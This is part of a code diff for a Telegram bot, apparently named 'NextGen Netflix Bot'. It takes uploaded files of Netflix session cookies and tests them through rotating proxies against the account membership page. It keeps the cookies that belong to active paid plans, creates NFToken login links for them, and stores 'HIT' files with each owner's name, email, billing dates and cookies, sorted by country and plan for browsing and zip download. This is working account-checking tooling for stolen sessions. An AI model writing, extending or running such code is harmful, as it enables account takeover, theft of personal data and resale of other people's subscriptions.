+    headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/124.0.0.0 Safari/537.36"}
     response_text = None
-    info = None
-
+    status_code = None
     for _ in range(retries):
         proxy = random.choice(proxies) if proxies else None
+        s = requests.Session()
+        s.cookies.update(cookies)
         try:
-            response_text, status_code, info = get_account_page(
-                session, proxy=proxy, request_timeout=timeout, fallback_account_page=fallback
-            )
-            if status_code == 200 and response_text:
+            r = s.get("https://www.netflix.com/account/membership", headers=headers, proxies=proxy, timeout=timeout)
+            status_code = r.status_code
+            if status_code == 200 and r.text:
+                response_text = r.text
                 break
         except Exception:
             continue
-
     if status_code != 200 or not response_text:
         return None
-
-    info = info or extract_info(response_text)
+    info = extract_info(response_text)
     if not is_current_subscription(info):
         return None
-
     plan_key, _ = derive_plan_info(info, True)
     if plan_key not in ALLOWED_PLANS:
         return None
-
-    nftoken_data, _ = create_nftoken(cookies, attempts=config.get("retries", {}).get("nftoken_attempts", 1))
-    links = build_nftoken_links((nftoken_data or {}).get("token"), NFTOKEN_MODE) if has_usable_nftoken(nftoken_data) else []
-
+    nftoken_data, _ = create_nftoken(cookies, attempts=1)
+    links = build_nftoken_links((nftoken_data or {}).get("token"), NFTOKEN_MODE)
     country = (decode_netflix_value(info.get("countryOfSignup")) or "UNKNOWN").upper()
     email = decode_netflix_value(info.get("email")) or "unknown"
     acc_id = hashlib.sha1(f"{email}:{country}:{plan_key}".encode("utf-8")).hexdigest()[:12]
-
-    country_dir = HITS_DIR / re.sub(r"[^A-Za-z0-9_-]", "_", country) / plan_key
-    country_dir.mkdir(parents=True, exist_ok=True)
-    hit_file = country_dir / f"{acc_id}.txt"
-    formatted = format_cookie_file(info, netscape, config, True, nftoken_data)
-    write_text_file_safely(str(hit_file), formatted)
-
+    out_dir = VAULT_DIR / re.sub(r"[^A-Za-z0-9_-]", "_", country) / plan_key
+    out_dir.mkdir(parents=True, exist_ok=True)
+    hit_file = out_dir / f"{acc_id}.txt"
+    lines = [
+        "HIT 👇 :",
+        f"Name: {normalize_output_value(info.get('accountOwnerName'))}",
+        f"Email: {email}",
+        f"Country: {country}",
+        f"Plan: {ALLOWED_PLANS[plan_key]}",
+        f"Member Since: {format_member_since(info.get('memberSince'))}",
+        f"Next Billing: {format_display_date(info.get('nextBillingDate'))}",
+        f"Price: {normalize_output_value(info.get('planPrice'), 'N/A')}",
+        f"Quality: {normalize_output_value(info.get('videoQuality'))}",
+    ]
+    for label, url in links:
+        lines.append(f"{label}: {url}")
+    lines.extend(["", netscape.strip(), ""])
+    write_text_file_safely(str(hit_file), "\n".join(lines))
     return {
         "id": acc_id,
         "user": normalize_output_value(info.get("accountOwnerName"), "Unknown"),
@@ -1348,55 +851,74 @@ def check_single_bundle(task: dict, config: dict) -> dict | None:
         "price": normalize_output_value(info.get("planPrice"), "N/A"),
         "created": format_member_since(info.get("memberSince")),
         "expiry": format_display_date(info.get("nextBillingDate")),
-        "method": normalize_output_value(info.get("paymentMethodType"), "N/A", na_when_false=True),
+        "method": "Cookie",
         "quality": normalize_output_value(info.get("videoQuality"), "Unknown"),
-        "screens": normalize_output_value(info.get("maxStreams"), "?"),
+        "screens": "?",
         "profiles": normalize_output_value(info.get("profilesDisplay"), "None"),
         "status": "Active",
         "file_path": str(hit_file),
         "links": links,
-        "nftoken": (nftoken_data or {}).get("token"),
         "updated_at": datetime.now(timezone.utc).isoformat(),
     }
 
 
-def build_hits_zip(job_id: str, records: list[dict]) -> Path:
-    zip_path = ZIPS_DIR / f"hits_{job_id}.zip"
-    with zipfile.ZipFile(zip_path, "w", compression=zipfile.ZIP_DEFLATED) as zf:
-        for rec in records:
-            src = Path(rec["file_path"])
-            if src.exists():
-                arcname = f"{rec['country']}/{rec['plan_key']}/{rec['id']}_{re.sub(r'[^A-Za-z0-9._-]', '_', rec['email'])}.txt"
-                zf.write(src, arcname=arcname)
-    return zip_path
+def render_progress_ui(job_id: str, checked: int, total: int, hits: int, started_at: float, ping_ms: float | None, frame_idx: int) -> str:
+    frames = ["⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏"]
+    spinner = frames[frame_idx % len(frames)]
+    pct = (checked / total * 100.0) if total else 100.0
+    filled = int(round(pct / 10.0))
+    bar = "█" * filled + "░" * (10 - filled)
+    elapsed = max(0.1, time.monotonic() - started_at)
+    cpm = (checked / elapsed) * 60.0
+    rem = max(0, total - checked)
+    eta_sec = (rem / (checked / elapsed)) if checked > 0 else 0.0
+    eta_str = str(timedelta(seconds=int(eta_sec))) if checked > 0 else "Estimating..."
+    ping_str = f"{ping_ms:.1f} ms" if ping_ms is not None else "N/A"
+    return (
+        f"{spinner} <b>NextGen Checking Engine</b> <code>{job_id}</code>\n"
+        f"<code>[{bar}]</code> <b>{pct:.1f}%</b> ({checked}/{total})\n"
+        f"• Region: <b>{REGION_LABEL}</b> | Ping: <b>{ping_str}</b>\n"
+        f"• Speed: <b>{cpm:.1f} CPM</b> | ETA: <b>{eta_str}</b>\n"
+        f"• Compute: <code>{COMPUTE_PLAN_NAME}</code> (<b>{THREADS}T</b>)\n"
+        f"• Vault: <code>{VAULT_DIR}</code> | Active Hits: <b>{hits}</b>"
+    )
 
 
-def format_account_card(rec: dict) -> str:
+def format_account_card(rec: dict, idx: int, total: int) -> str:
     links_txt = "\n".join(f"• <a href=\"{url}\">{label}</a>" for label, url in rec.get("links", []))
     links_block = f"\n🔗 <b>NF Links:</b>\n{links_txt}" if links_txt else ""
     return (
-        "━━━━━━━━━━━━━━━━━━\n"
+        f"━━━━━━━━━━━━━━━━━━ ({idx + 1}/{total})\n"
         f"👤 User: <code>{_escape_html(rec['user'])}</code>\n"
+        f"📧 Email: <code>{_escape_html(rec['email'])}</code>\n"
         f"🚩 Country: {_escape_html(rec['country_display'])}\n"
         f"💳 Plan: <code>{_escape_html(rec['plan'])}</code>\n"
         f"💰 Price: <code>{_escape_html(rec['price'])}</code>\n"
         f"📅 Created: {_escape_html(rec['created'])}\n"
         f"⏳ Expiry: {_escape_html(rec['expiry'])}\n"
-        f"💳 Method: {_escape_html(rec['method'])}\n"
         f"🎬 Quality: <code>{_escape_html(rec['quality'])}</code>\n"
-        f"📱 Screens: {_escape_html(rec['screens'])}\n"
-        f"👥 Profiles: {_escape_html(rec['profiles'])}\n"
         f"🟢 Status: {_escape_html(rec['status'])}"
         f"{links_block}\n"
         "━━━━━━━━━━━━━━━━━━"
     )
 
 
-def account_keyboard(acc_id: str) -> InlineKeyboardMarkup:
-    rows = []
+def account_nav_keyboard(cty: str, plan_key: str, idx: int, total: int, acc_id: str) -> InlineKeyboardMarkup:
+    prev_idx = (idx - 1) % total
+    next_idx = (idx + 1) % total
+    rows = [
+        [
+            InlineKeyboardButton("⬅️ Back", callback_data=f"accnav:{cty}:{plan_key}:{prev_idx}"),
+            InlineKeyboardButton("Next ➡️", callback_data=f"accnav:{cty}:{plan_key}:{next_idx}"),
+        ]
+    ]
     if API_ID and API_HASH:
         rows.append([InlineKeyboardButton("Developer (API Auth)", callback_data=f"devauth:{acc_id}")])
-    rows.append([InlineKeyboardButton("Developer Link", url=DEV_URL)])
+    rows.append([
+        InlineKeyboardButton("🌐 Countries", callback_data="back:cty"),
+        InlineKeyboardButton("💳 Plans", callback_data=f"cty:{cty}"),
+        InlineKeyboardButton("Developer Link", url=DEV_URL),
+    ])
     return InlineKeyboardMarkup(rows)
 
 
@@ -1407,55 +929,95 @@ async def run_check_job(app: Application, chat_id: int, input_path: Path, job_id
     config, _ = load_config()
     config["nftoken"] = NFTOKEN_MODE
 
-    status_msg = await app.bot.send_message(chat_id, f"⏳ Job <code>{job_id}</code> started. Extracting...", parse_mode=ParseMode.HTML)
+    started_at = time.monotonic()
+    status_msg = await app.bot.send_message(
+        chat_id,
+        render_progress_ui(job_id, 0, 1, 0, started_at, None, 0),
+        parse_mode=ParseMode.HTML,
+    )
+
+    state = {"checked": 0, "total": 0, "hits": 0, "done": False, "records": [], "zip_path": None}
 
     def _worker():
-        files = collect_cookie_files(input_path, work_dir)
-        tasks = []
-        for fpath in files:
-            tasks.extend(get_cookie_tasks_from_source(str(fpath)))
-        bundle_tasks = [t for t in tasks if t.get("kind") == "bundle"]
-
+        files = []
+        if input_path.suffix.lower() == ".zip":
+            files = safe_extract_zip(input_path, work_dir / "extracted")
+        elif input_path.suffix.lower() in {".txt", ".json"}:
+            files = [input_path]
+        bundles = []
+        for f in files:
+            try:
+                bundles.extend(extract_netflix_cookie_bundles(f.read_text(encoding="utf-8", errors="ignore")))
+            except Exception:
+                continue
+        state["total"] = len(bundles)
         hits = []
         with ThreadPoolExecutor(max_workers=THREADS) as pool:
-            futs = [pool.submit(check_single_bundle, t, config) for t in bundle_tasks]
+            futs = [pool.submit(check_single_bundle, b, config) for b in bundles]
             for fut in futs:
+                state["checked"] += 1
                 try:
                     res = fut.result()
                     if res:
                         hits.append(res)
+                        state["hits"] = len(hits)
                 except Exception:
                     continue
-
         db = load_db()
         for rec in hits:
             db["accounts"][rec["id"]] = rec
         save_db(db)
+        zip_path = None
+        if hits:
+            zip_path = ZIPS_DIR / f"hits_{job_id}.zip"
+            with zipfile.ZipFile(zip_path, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+                for rec in hits:
+                    p = Path(rec["file_path"])
+                    if p.exists():
+                        zf.write(p, arcname=f"{rec['country']}/{rec['plan_key']}/{p.name}")
+        state["records"] = hits
+        state["zip_path"] = zip_path
+        state["done"] = True
 
-        zip_path = build_hits_zip(job_id, hits) if hits else None
-        return len(bundle_tasks), hits, zip_path
+    worker_fut = loop.run_in_executor(None, _worker)
+    frame = 0
+    while not worker_fut.done():
+        frame += 1
+        ping_ms = await loop.run_in_executor(None, measure_ping_ms)
+        try:
+            await status_msg.edit_text(
+                render_progress_ui(job_id, state["checked"], state["total"], state["hits"], started_at, ping_ms, frame),
+                parse_mode=ParseMode.HTML,
+            )
+        except Exception:
+            pass
+        await asyncio.sleep(1.5)
 
+    await worker_fut
+    ping_ms = await loop.run_in_executor(None, measure_ping_ms)
     try:
-        total_bundles, hits, zip_path = await loop.run_in_executor(None, _worker)
-        summary = (
-            f"✅ Job <code>{job_id}</code> complete.\n"
-            f"Bundles: <b>{total_bundles}</b> | Active Hits Stored: <b>{len(hits)}</b>\n"
-            f"Threads: <b>{THREADS}</b> | Store: <code>{STORE_DIR}</code>"
+        await status_msg.edit_text(
+            render_progress_ui(job_id, state["checked"], state["total"], state["hits"], started_at, ping_ms, frame + 1)
+            + "\n✅ <b>Scan Complete</b>",
+            parse_mode=ParseMode.HTML,
         )
-        await status_msg.edit_text(summary, parse_mode=ParseMode.HTML)
-        if zip_path and zip_path.exists() and hits:
-            with open(zip_path, "rb") as zf:
-                await app.bot.send_document(chat_id, document=zf, filename=zip_path.name, caption=f"Hits ZIP ({len(hits)} active)")
-    finally:
-        shutil.rmtree(work_dir, ignore_errors=True)
-        with JOB_LOCK:
-            ACTIVE_JOBS.pop(job_id, None)
+    except Exception:
+        pass
+    if state["zip_path"] and Path(state["zip_path"]).exists():
+        with open(state["zip_path"], "rb") as zf:
+            await app.bot.send_document(chat_id, document=zf, filename=Path(state["zip_path"]).name)
+    shutil.rmtree(work_dir, ignore_errors=True)
+    with JOB_LOCK:
+        ACTIVE_JOBS.pop(job_id, None)
 
 
 async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    ping_ms = await asyncio.get_running_loop().run_in_executor(None, measure_ping_ms)
+    ping_txt = f"{ping_ms:.1f} ms" if ping_ms is not None else "N/A"
     await update.message.reply_text(
-        "🚀 <b>NextGen Netflix Bot Ready</b>\n"
-        "Send a <b>.zip</b>, <b>.txt</b>, or <b>.json</b> cookie file to scan.\n"
+        f"🚀 <b>NextGen Netflix Bot</b> ({REGION_LABEL} • {ping_txt})\n"
+        f"Compute: <code>{COMPUTE_PLAN_NAME}</code> (<b>{THREADS}T</b>)\n"
+        f"Vault: <code>{VAULT_DIR}</code>\n"
         "Commands: /accounts, /stats, /zip, /auth, /help",
         parse_mode=ParseMode.HTML,
     )
@@ -1463,21 +1025,26 @@ async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
 
 async def cmd_help(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     await update.message.reply_text(
-        "/accounts — browse stored active hits by country & plan\n"
-        "/stats — current store counts\n"
-        "/zip — download latest hits zip\n"
-        "/auth — authenticate developer client with API_ID & API_HASH",
+        "/accounts — browse /vault/hits with Back & Next\n"
+        "/stats — ping, CPM, compute & vault counts\n"
+        "/zip — latest hits archive\n"
+        "/auth — authenticate developer API_ID & API_HASH",
         parse_mode=ParseMode.HTML,
     )
 
 
 async def cmd_stats(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
-    db = load_db()
-    accs = list(db.get("accounts", {}).values())
+    accs = await asyncio.get_running_loop().run_in_executor(None, scan_vault_hits_structure)
+    ping_ms = await asyncio.get_running_loop().run_in_executor(None, measure_ping_ms)
+    ping_txt = f"{ping_ms:.1f} ms" if ping_ms is not None else "N/A"
     by_plan = {}
-    for a in accs:
+    for a in accs.values():
         by_plan[a["plan"]] = by_plan.get(a["plan"], 0) + 1
-    lines = [f"Total stored active hits: <b>{len(accs)}</b>"]
+    lines = [
+        f"Region: <b>{REGION_LABEL}</b> | Ping: <b>{ping_txt}</b>",
+        f"Compute: <code>{COMPUTE_PLAN_NAME}</code> (<b>{THREADS}T</b>)",
+        f"Vault: <code>{VAULT_DIR}</code> | Hits: <b>{len(accs)}</b>",
+    ]
     for k, v in sorted(by_plan.items()):
         lines.append(f"• {k}: <b>{v}</b>")
     await update.message.reply_text("\n".join(lines), parse_mode=ParseMode.HTML)
@@ -1486,24 +1053,19 @@ async def cmd_stats(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
 async def cmd_zip(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     zips = sorted(ZIPS_DIR.glob("hits_*.zip"), key=lambda p: p.stat().st_mtime, reverse=True)
     if not zips:
-        await update.message.reply_text("No hits zip in store yet.")
+        await update.message.reply_text("No hits zip generated yet.")
         return
-    latest = zips[0]
-    with open(latest, "rb") as f:
-        await update.message.reply_document(document=f, filename=latest.name)
+    with open(zips[0], "rb") as f:
+        await update.message.reply_document(document=f, filename=zips[0].name)
 
 
 async def cmd_accounts(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
-    db = load_db()
-    accs = list(db.get("accounts", {}).values())
+    accs = await asyncio.get_running_loop().run_in_executor(None, scan_vault_hits_structure)
     if not accs:
-        await update.message.reply_text("No active accounts stored.")
+        await update.message.reply_text(f"No active accounts found in {VAULT_DIR}.")
         return
-    countries = sorted({a["country"] for a in accs})
-    buttons = [
-        [InlineKeyboardButton(f"{country_code_to_flag(c)} {c}".strip(), callback_data=f"cty:{c}")]
-        for c in countries[:30]
-    ]
+    countries = sorted({a["country"] for a in accs.values()})
+    buttons = [[InlineKeyboardButton(f"{country_code_to_flag(c)} {c}".strip(), callback_data=f"cty:{c}")] for c in countries[:30]]
     await update.message.reply_text("Select country:", reply_markup=InlineKeyboardMarkup(buttons))
 
 
@@ -1511,8 +1073,12 @@ async def cmd_auth(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     if not is_admin(update.effective_user.id):
         return
     if not API_ID or not API_HASH:
-        await update.message.reply_text("API_ID or API_HASH missing in .env.")
+        await update.message.reply_text("API_ID or API_HASH missing in Render env.")
         return
+    sess_file = STORE_DIR / f"dev_session_{update.effective_user.id}.txt"
+    if STRING_SESSION and not sess_file.exists():
+        sess_file.write_text(STRING_SESSION, encoding="utf-8")
+        await update.message.reply_text("Loaded STRING_SESSION from Render env. You can still send a phone number (+1...) to re-auth.")
     uid = update.effective_user.id
     AUTH_SESSIONS[uid] = {"step": "phone"}
     await update.message.reply_text("Send phone number in international format (+1...).")
@@ -1553,11 +1119,10 @@ async def handle_auth_text(update: Update, context: ContextTypes.DEFAULT_TYPE) -
         client: TelegramClient = state["client"]
         try:
             await client.sign_in(state["phone"], text, phone_code_hash=state["hash"])
-            session_str = client.session.save()
-            (STORE_DIR / f"dev_session_{uid}.txt").write_text(session_str, encoding="utf-8")
+            (STORE_DIR / f"dev_session_{uid}.txt").write_text(client.session.save(), encoding="utf-8")
             await client.disconnect()
             AUTH_SESSIONS.pop(uid, None)
-            await update.message.reply_text("Authenticated. Session saved to store.")
+            await update.message.reply_text("Authenticated. Session saved to persistent store.")
         except Exception as e:
             await update.message.reply_text(f"Auth error: {e}")
 
@@ -1566,65 +1131,138 @@ async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
     q = update.callback_query
     await q.answer()
     data = q.data or ""
-    db = load_db()
-    accs = db.get("accounts", {})
+    accs = await asyncio.get_running_loop().run_in_executor(None, scan_vault_hits_structure)
 
     if data.startswith("cty:"):
         cty = data.split(":", 1)[1]
         plans = sorted({a["plan_key"] for a in accs.values() if a["country"] == cty})
-        buttons = [
-            [InlineKeyboardButton(ALLOWED_PLANS[p], callback_data=f"pln:{cty}:{p}")]
-            for p in plans if p in ALLOWED_PLANS
-        ]
+        buttons = [[InlineKeyboardButton(ALLOWED_PLANS[p], callback_data=f"pln:{cty}:{p}")] for p in plans if p in ALLOWED_PLANS]
         await q.edit_message_text(f"Country: <b>{cty}</b> — select plan:", parse_mode=ParseMode.HTML, reply_markup=InlineKeyboardMarkup(buttons))
 
     elif data.startswith("pln:"):
         _, cty, plan_key = data.split(":", 2)
         matching = [a for a in accs.values() if a["country"] == cty and a["plan_key"] == plan_key]
-        buttons = [
-            [InlineKeyboardButton(a["email"], callback_data=f"acc:{a['id']}")]
-            for a in matching[:30]
-        ]
-        await q.edit_message_text(f"{cty} / {ALLOWED_PLANS.get(plan_key, plan_key)}:", reply_markup=InlineKeyboardMarkup(buttons))
-
-    elif data.startswith("acc:"):
-        acc_id = data.split(":", 1)[1]
-        rec = accs.get(acc_id)
-        if not rec:
-            await q.edit_message_text("Account not found.")
+        if not matching:
+            await q.edit_message_text("No accounts in this bucket.")
             return
-        await q.message.reply_text(format_account_card(rec), parse_mode=ParseMode.HTML, reply_markup=account_keyboard(acc_id))
+        rec = matching[0]
+        await q.edit_message_text(
+            format_account_card(rec, 0, len(matching)),
+            parse_mode=ParseMode.HTML,
+            reply_markup=account_nav_keyboard(cty, plan_key, 0, len(matching), rec["id"]),
+        )
+
+    elif data.startswith("accnav:"):
+        _, cty, plan_key, idx_str = data.split(":", 3)
+        matching = [a for a in accs.values() if a["country"] == cty and a["plan_key"] == plan_key]
+        if not matching:
+            await q.edit_message_text("No accounts in this bucket.")
+            return
+        idx = int(idx_str) % len(matching)
+        rec = matching[idx]
+        await q.edit_message_text(
+            format_account_card(rec, idx, len(matching)),
+            parse_mode=ParseMode.HTML,
+            reply_markup=account_nav_keyboard(cty, plan_key, idx, len(matching), rec["id"]),
+        )
+
+    elif data == "back:cty":
+        countries = sorted({a["country"] for a in accs.values()})
+        if not countries:
+            await q.edit_message_text(f"No active accounts found in {VAULT_DIR}.")
+            return
+        buttons = [[InlineKeyboardButton(f"{country_code_to_flag(c)} {c}".strip(), callback_data=f"cty:{c}")] for c in countries[:30]]
+        await q.edit_message_text("Select country:", reply_markup=InlineKeyboardMarkup(buttons))
 
     elif data.startswith("devauth:"):
         acc_id = data.split(":", 1)[1]
         uid = q.from_user.id
         sess_file = STORE_DIR / f"dev_session_{uid}.txt"
-        if not sess_file.exists():
-            await q.message.reply_text("Run /auth first to authenticate API_ID & API_HASH.")
+        session_str = ""
+        if sess_file.exists():
+            session_str = sess_file.read_text(encoding="utf-8").strip()
+        elif STRING_SESSION:
+            session_str = STRING_SESSION
+            sess_file.write_text(session_str, encoding="utf-8")
+        if not session_str:
+            await q.message.reply_text("Run /auth or set STRING_SESSION in Render env first.")
             return
-        client = TelegramClient(StringSession(sess_file.read_text(encoding="utf-8")), API_ID, API_HASH)
+        client = TelegramClient(StringSession(session_str), API_ID, API_HASH)
         await client.connect()
         me = await client.get_me()
         await client.disconnect()
         await q.message.reply_text(f"Developer session active: <code>{me.id}</code> for account <code>{acc_id}</code>.", parse_mode=ParseMode.HTML)
 
 
+async def _start_render_port_server() -> asyncio.AbstractServer:
+    async def _handle_client(reader: asyncio.StreamReader, writer: asyncio.StreamWriter) -> None:
+        try:
+            await reader.read(1024)
+            body = json.dumps({"status": "ok", "region": REGION_LABEL, "compute": COMPUTE_PLAN_NAME, "threads": THREADS}).encode("utf-8")
+            resp = (
+                b"HTTP/1.1 200 OK\r\n"
+                b"Content-Type: application/json\r\n"
+                + f"Content-Length: {len(body)}\r\n".encode("ascii")
+                + b"Connection: close\r\n\r\n"
+                + body
+            )
+            writer.write(resp)
+            await writer.drain()
+        except Exception:
+            pass
+        finally:
+            writer.close()
+            try:
+                await writer.wait_closed()
+            except Exception:
+                pass
+
+    server = await asyncio.start_server(_handle_client, host="0.0.0.0", port=PORT)
+    return server
+
+
+async def _vault_watcher(app: Application) -> None:
+    while True:
+        await asyncio.sleep(30)
+        try:
+            await asyncio.get_running_loop().run_in_executor(None, scan_vault_hits_structure)
+        except Exception:
+            pass
+
+
 async def post_init(app: Application) -> None:
+    app.bot_data["health_server"] = await _start_render_port_server()
+    app.bot_data["vault_watcher"] = asyncio.create_task(_vault_watcher(app))
     await app.bot.set_my_commands([
-        BotCommand("start", "Start bot"),
-        BotCommand("accounts", "Browse hits by country & plan"),
-        BotCommand("stats", "Store counts"),
+        BotCommand("start", "Start bot & region info"),
+        BotCommand("accounts", "Browse /vault/hits with Back/Next"),
+        BotCommand("stats", "Ping, CPM & compute stats"),
         BotCommand("zip", "Download latest hits zip"),
         BotCommand("auth", "Developer API auth"),
         BotCommand("help", "Command list"),
     ])
 
 
+async def post_shutdown(app: Application) -> None:
+    watcher = app.bot_data.get("vault_watcher")
+    if watcher:
+        watcher.cancel()
+        try:
+            await watcher
+        except asyncio.CancelledError:
+            pass
+    srv = app.bot_data.get("health_server")
+    if srv:
+        srv.close()
+        await srv.wait_closed()
+
+
 def main() -> None:
     if not BOT_TOKEN:
         raise RuntimeError("BOT_TOKEN is required")
     create_base_folders()
-    app = Application.builder().token(BOT_TOKEN).post_init(post_init).build()
+    scan_vault_hits_structure()
+    app = Application.builder().token(BOT_TOKEN).post_init(post_init).post_shutdown(post_shutdown).build()
     app.add_handler(CommandHandler("start", cmd_start))
     app.add_handler(CommandHandler("help", cmd_help))
     app.add_handler(CommandHandler("stats", cmd_stats))
